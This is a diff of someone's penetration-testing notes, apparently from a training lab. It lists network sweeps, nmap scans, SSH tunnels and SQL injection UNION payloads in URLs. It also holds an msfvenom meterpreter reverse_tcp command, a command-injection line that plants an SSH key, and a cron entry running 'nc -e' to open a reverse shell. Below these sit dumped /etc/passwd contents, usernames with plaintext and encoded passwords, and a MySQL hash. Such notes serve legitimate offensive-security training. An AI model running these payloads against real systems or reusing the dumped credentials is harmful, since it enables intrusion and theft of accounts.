@@ -2,7 +2,7 @@
 lin-ops: RHDU-503-M qYL2uTC1X3qJMlq 10.50.26.45 http://10.50.20.250:8000
 greybox: RHDU-503-M qYL2uTC1X3qJMlq 10.50.38.68
 
-ping sweep: for i in {1..254};do (ping -c 1 <IP>.$i 2>/dev/null | grep "bytes from" &);done
+ping sweep: for i in {1..254};do (ping -c 1 192.168.28.$i 2>/dev/null | grep "bytes from" &);done
 
 nmap -v -sT -Pn -T4 --script discovery 192.168.28.100
 
@@ -20,7 +20,7 @@ ssh student@10.50.38.68 -L 4444:192.168.28.111:8080
 http://10.50.40.232/uniondemo.php?Selection=3 UNION select table_schema, table_name, table_column FROM information_schema.columns
 
 
-http://localhost:10034/cases/productsCategory.php?category=1 UNION select username,password,email FROM sqlinjection.members
+http://localhost:10034/cases/productsCategory.php?product=7 UNION select username,name,user_id FROM siteusers.users
 
 
 
@@ -127,4 +127,42 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.50.26.45 lport=4444 -b "\x0
 www-data:x:33:33:www-data:/var/www:/bin/bash
 
 ; echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDPQXLFnZxl1JlSgGGtTwUUfMHvsVV20ISA1EZfA04OaX+k5EEifA83bBwsuaM/EkPFvLyi8jL3bmxGnNx/PxR7VXfprON+h3qoqmn9dJbGgwGwXSYmF+XC1Om2lZx2N61gOCtkb7mqq2BHo6b3WUB5yvPlCIWM31TwAzzJzLsW5DpIxUGaKt9o0h4ux/LRbayLQWVISRJp8TZUliKdSGyKe3mi1F9OKu7d7Huhh8suOoF14mdTygWy7iyD2AvHzzOrrmT0P9qNmKiJW7lYHVNkGjc+Jagg0wtLqMVRXiVtOIZ7VNrqCAYWQ1p9mlOXBhb2GYXhQ2OKfVdHaNj5jrvz student@lin-ops" >> /var/www/.ssh/authorized_keys
+
+
+ghjcnbnenrf
+
+* * * * * nc -e 192.168.28.135 33403 /bin/bash
+
+
+root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin bin:x:2:2:bin:/bin:/usr/sbin/nologin sys:x:3:3:sys:/dev:/usr/sbin/nologin sync:x:4:65534:sync:/bin:/bin/sync games:x:5:60:games:/usr/games:/usr/sbin/nologin man:x:6:12:man:/var/cache/man:/usr/sbin/nologin lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin mail:x:8:8:mail:/var/mail:/usr/sbin/nologin news:x:9:9:news:/var/spool/news:/usr/sbin/nologin uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin proxy:x:13:13:proxy:/bin:/usr/sbin/nologin www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin backup:x:34:34:backup:/var/backups:/usr/sbin/nologin list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin systemd-network:x:100:102:systemd Network Management,,,:/run/systemd/netif:/usr/sbin/nologin systemd-resolve:x:101:103:systemd Resolver,,,:/run/systemd/resolve:/usr/sbin/nologin syslog:x:102:106::/home/syslog:/usr/sbin/nologin messagebus:x:103:107::/nonexistent:/usr/sbin/nologin _apt:x:104:65534::/nonexistent:/usr/sbin/nologin lxd:x:105:65534::/var/lib/lxd/:/bin/false uuidd:x:106:110::/run/uuidd:/usr/sbin/nologin dnsmasq:x:107:65534:dnsmasq,,,:/var/lib/misc:/usr/sbin/nologin landscape:x:108:112::/var/lib/landscape:/usr/sbin/nologin sshd:x:109:65534::/run/sshd:/usr/sbin/nologin pollinate:x:110:1::/var/cache/pollinate:/bin/false ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash mysql:x:111:115:MySQL Server,,,:/nonexistent:/bin/false user2:x:1001:1001::/home/user2:/bin/sh 
+
+
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+
+PublicAffairs@TargetCorp.com
+
+Array ( [0] => user2 [name] => user2 [1] => RntyrfVfNER78 [pass] => RntyrfVfNER78 ) 1Array ( [0] => user3 [name] => user3 [1] => Obo4GURRnccyrf [pass] => Obo4GURRnccyrf ) 1Array ( [0] => Lee_Roth [name] => Lee_Roth [1] => anotherpassword4THEages [pass] => anotherpassword4THEages ) 1
+
+
+
+HAM                     | 32 | $15
+--                      | -- | --
+Aaron                   | 1 | $Aaron
+user2                   | 2 | $user2
+user3                   | 3 | $user3
+Lroth                   | 4 | $Lee_Roth
+ncnffjbeqlCn$jbeq       | 1 | $Aaron     apasswordyPa$word
+RntyrfVfNER78           | 2 | $user2
+Obo4GURRnccyrf          | 3 | $user3
+anotherpassword4THEages | 4 | $Lroth
+
+
+
+localhost | *BF207353FF1EAA9EBA7DD87E37E6D278746F17CD | $webuser
+
+
+192.168.28.172
+192.168.28.181
+192.168.28.190
+
 ```
